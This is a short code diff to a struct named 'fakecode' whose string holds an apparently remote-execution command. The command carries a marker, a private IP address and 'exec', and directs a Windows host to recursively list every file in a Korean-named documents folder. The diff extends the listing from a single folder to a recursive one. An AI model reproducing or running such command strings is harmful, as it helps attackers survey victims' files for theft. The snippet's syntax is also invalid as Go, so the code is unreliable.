@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`dir d:\문건\`^^_^^"  
+    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`cd d:\문건\ && dir /s`^^_^^"  
 
 
 
